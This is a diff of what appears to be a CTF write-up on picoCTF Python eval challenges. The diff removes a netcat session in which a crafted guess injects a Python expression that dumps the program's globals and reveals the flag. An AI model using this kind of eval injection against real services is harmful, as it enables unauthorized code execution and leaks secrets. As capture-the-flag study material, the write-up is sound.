@@ -190,20 +190,6 @@ guess> flag[21:26]
 You must guess a 5-digit code!
 ```
 
-```
-$ nc python.picoctf.com 6362
-Master Mind Game
-I've set my code. Guess it!
-Rules: You should input your guesses as 5 digits separated by commas.
-       I will respond by marking the correct digits with a 2, marking
-       digits in the wrong place with a 1, and marking wrong digits 0.
-guess> __import__('sys').stdout.write(str(globals()))
-{'randint': <bound method Random.randint of <random.Random object at 0x23e9400>>, '__builtins__': <module '__builtin__' (built-in)>, '__file__': '/home/py2/task2.py', '__package__': None, 'flag': 'i_are_a_pyeval_mastermind', 'mm_code': (5, 1, 5, 7, 8), '__name__': '__main__', '__doc__': None, 'printpegs': <function printpegs at 0x7fe7231d8c08>}Traceback (most recent call last):
-  File "/home/py2/task2.py", line 26, in <module>
-    if len(guess) != 5:
-TypeError: object of type 'NoneType' has no len()
-```
-
 ## eval3
 
 TODO
